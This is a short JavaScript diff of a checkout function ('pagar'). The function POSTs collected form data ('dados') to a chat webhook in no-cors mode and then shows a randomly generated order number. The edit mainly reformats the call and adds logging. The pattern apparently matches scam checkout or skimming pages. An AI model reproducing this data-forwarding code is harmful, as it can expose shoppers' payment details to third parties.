@@ -477,10 +477,17 @@ function pagar(){
   } catch(_){}
 
   fetch(WEBHOOK, {
-    method: "POST", mode: "no-cors",
-    headers: {"Content-Type": "application/json"},
-    body: JSON.stringify({ content: "```json\n" + JSON.stringify(dados, null, 2) + "\n```" })
-  }).catch(() => {});
+  method: "POST",
+  mode: "no-cors",
+  headers: {"Content-Type": "application/json"},
+  body: JSON.stringify({
+    content: "```json\n" + JSON.stringify(dados, null, 2) + "\n```"
+  })
+}).then(() => {
+  console.log("Requisição enviada ao navegador.");
+}).catch((erro) => {
+  console.error("Erro no envio:", erro);
+});
 
   setTimeout(() => {
     const pedido = "ZTW-" + Math.floor(100000 + Math.random() * 899999);
